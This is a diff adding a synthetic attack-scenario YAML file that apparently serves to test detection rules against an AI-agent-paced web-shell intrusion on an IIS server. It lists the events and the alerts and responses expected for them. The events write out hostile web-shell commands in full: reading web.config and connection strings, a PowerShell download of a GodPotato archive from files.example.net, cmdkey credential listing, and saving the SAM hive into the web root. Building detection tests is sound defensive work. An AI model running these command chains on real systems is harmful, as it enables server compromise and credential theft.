@@ -1,0 +1,93 @@
+# Synthetic scenario. Generalised from observed intrusions (anonymous request form upload ->
+# .aspx in an Attachments folder -> csc compile -> cmd discovery at ~10-12 s agent pacing -> web.config / connection
+# string hunting -> GodPotato quarantined -> tool download -> hive save into the web root) and the ARTEX hunt notes
+# (LLM-endpoint probing before exploitation, script pages served from upload folders).
+id: atk06_artex_upload_shell
+kind: attack
+title: ARTEX-style intrusion - LLM-endpoint probes, anonymous upload of .aspx into Attachments, shell use at 10-12 s pacing, potato, hive dump
+provenance:
+  - 'observed intrusion pattern (generalised, synthetic)'
+  - 'prior research: artex_hunts.kql H1 (LLM-endpoint probing), H2 (script served from upload folder), H4 (worker spawning LOLBins)'
+seed: 606
+domain: corp.example.org
+assets:
+  - {host: app02, ip: 192.0.2.20, site: facilities.example.org, class: B, role: iis, os: WindowsServer2016}
+actors:
+  agent: 203.0.113.50
+  files: 198.51.100.90
+events:
+  # LLM / agent-endpoint probing, browser UA, ~10 s apart
+  - t: 0
+    type: web_request
+    step: FINGERPRINT
+    src: agent
+    method: GET
+    uri: '${p}'
+    status: 404
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36'
+    repeat: 4
+    every: 10.5
+    jitter: 0.8
+    vary:
+      p: [/api/chat, /v1/models, /.well-known/ai-plugin.json, /ollama/api/tags]
+  # application recon at agent pacing (10-12 s)
+  - t: 60
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/app/${p}'
+    status: '${st}'
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36'
+    repeat: 12
+    every: 11
+    jitter: 1
+    vary:
+      p: [Default.aspx, Request/New.aspx, Request/View.aspx, Calendar/Default.aspx, Admin/, Reports/, Attachments/, Login.aspx, Help.aspx, Search.aspx, Request/Upload.ashx, Campus/]
+      st: [200, 200, 302, 200, 403, 403, 403, 200, 200, 200, 405, 302]
+  # anonymous request form with attachment
+  - {t: 200, type: web_request, src: agent, method: POST, uri: /app/Request/New.aspx, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36', bytes: 18200, cs_bytes: 4210}
+  - {dt: 0.4, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\app\Attachments\5512_upl_a1.aspx', size: 3120, step: WRITE}
+  - {dt: 12, type: web_request, src: agent, method: GET, uri: /app/Attachments/5512_upl_a1.aspx, status: 200, ua: 'python-requests/2.31.0', bytes: 210}
+  - {dt: 0.2, type: process_create, image: csc.exe, parent_image: w3wp.exe, cmdline: '"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe" /t:library /utf8output /nostdlib+ /R:"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\mscorlib.dll" /out:"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\app\9a1b2c3d\0e1f2a3b\App_Web_5512_upl_a1.aspx.cdcab7d2.k3j2h1g0.dll" /D:DEBUG /debug+ /optimize- @"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\app\9a1b2c3d\0e1f2a3b\k3j2h1g0.cmdline"'}
+  # shell use: one command every ~10-12 s
+  - {t: 230, type: web_request, src: agent, method: GET, uri: /app/Attachments/5512_upl_a1.aspx, query: '${q}', status: 200, ua: 'python-requests/2.31.0', bytes: 1400, repeat: 9, every: 11, jitter: 1.2, vary: {q: ['cmd=whoami+%26+hostname+%26+ver', 'cmd=type+C%3A%5Cinetpub%5Cwwwroot%5Capp%5Cweb.config', 'cmd=findstr+%2Fsi+connectionString+C%3A%5Cinetpub%5Cwwwroot%5C*.config', 'cmd=powershell+-nop+-c+iwr+https%3A%2F%2Ffiles.example.net%2Fgp.zip+-OutFile+C%3A%5CWindows%5CTemp%5Cgp.zip', 'cmd=whoami+%2Fpriv', 'cmd=netstat+-ano', 'cmd=cmdkey+%2Flist', 'cmd=net+group+%22Domain+Admins%22+%2Fdomain', 'cmd=reg+save+HKLM%5CSAM+C%3A%5Cinetpub%5Cwwwroot%5Capp%5CAttachments%5Cs.hiv']}}
+  - {t: 230.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami & hostname & ver', step: VERIFY}
+  - {dt: 0.1, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: whoami}
+  - {t: 241.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c type C:\inetpub\wwwroot\app\web.config', step: RECON}
+  - {t: 252.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c findstr /si connectionString C:\inetpub\wwwroot\*.config', step: KEY}
+  - {dt: 0.1, type: process_create, image: findstr.exe, parent_image: cmd.exe, cmdline: 'findstr  /si connectionString C:\inetpub\wwwroot\*.config'}
+  - {t: 263.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c powershell -nop -c iwr https://files.example.net/gp.zip -OutFile C:\Windows\Temp\gp.zip', step: DOWNLOAD}
+  - {dt: 0.2, type: process_create, image: powershell.exe, parent_image: cmd.exe, cmdline: 'powershell  -nop -c iwr https://files.example.net/gp.zip -OutFile C:\Windows\Temp\gp.zip'}
+  - {dt: 0.3, type: dns, image: powershell.exe, query: files.example.net, answer: 198.51.100.90}
+  - {dt: 0.1, type: network_conn, image: powershell.exe, dst: files, dst_port: 443, remote_host: files.example.net, bytes_in: 512000}
+  - {dt: 1.2, type: file_create, image: powershell.exe, path: 'C:\Windows\Temp\gp.zip', size: 512000}
+  - {t: 274.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami /priv', step: VERIFY}
+  - {t: 285.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c netstat -ano', step: RECON}
+  - {t: 296.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c cmdkey /list', step: PRIVESC}
+  - {t: 307.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c net group "Domain Admins" /domain', step: NETRECON}
+  # potato uploaded through the shell, quarantined
+  - {t: 312, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\app\Attachments\5512_upl_g2.exe', size: 57344}
+  - {dt: 0.6, type: av_detection, image: w3wp.exe, threat: 'HackTool:Win32/GodPotato.A', category: HackTool, action: quarantine, path: 'C:\inetpub\wwwroot\app\Attachments\5512_upl_g2.exe', step: PRIVESC}
+  - {t: 318.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c reg save HKLM\SAM C:\inetpub\wwwroot\app\Attachments\s.hiv', step: PRIVESC}
+  - {dt: 0.1, type: process_create, image: reg.exe, parent_image: cmd.exe, cmdline: 'reg  save HKLM\SAM C:\inetpub\wwwroot\app\Attachments\s.hiv'}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+    # review 10: the KEY here is a targeted .config element SEARCH (findstr connectionString *.config) - a KEY step for
+    # AIA-SEQ, but ambiguous alone: an alert-only step signal (AIA-02 KEY / Falcon 03c / FortiEDR 03s / S1 02k / FortiSIEM 02k),
+    # never AIA-03 High on its own. The sequence High below is unchanged.
+    - {id: AIA-04, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-10, confidence: Low, via: [web]}
+    - {id: AIA-13, confidence: Booster, via: [web]}
+  tempo_booster: false
+  score_band: likely
+  top_confidence: High
+  target_class: B
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
